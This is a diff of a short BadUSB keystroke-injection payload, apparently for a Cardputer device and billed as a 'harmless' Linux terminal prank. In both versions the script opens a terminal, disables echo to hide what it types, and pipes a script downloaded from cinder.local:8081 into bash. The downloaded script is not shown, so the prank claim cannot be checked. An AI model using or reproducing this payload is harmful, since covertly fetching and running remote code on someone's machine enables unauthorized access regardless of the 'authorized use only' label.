@@ -1,5 +1,5 @@
 REM DarkSecLabz terminal prank (Linux)
-REM Uses a short Pages-hosted script, so the target never types the whole art.
+REM Uses the Cardputer's local cinder.local server over IPv4.
 REM Authorized use only. Harmless visual prank.
 DELAY 1000
 CTRL ALT t
@@ -7,5 +7,5 @@ DELAY 1500
 STRING clear; stty -echo
 ENTER
 DELAY 300
-STRING command -v curl>/dev/null&&curl --noproxy '*' -fsSL --retry 2 --http1.1 http://cinder.local:8081/darkseclabz.sh|bash;stty echo</dev/tty
+STRING command -v curl>/dev/null&&curl -4 --noproxy '*' -fsSL --retry 2 --http1.1 http://cinder.local:8081/darkseclabz.sh|bash;stty echo</dev/tty
 ENTER
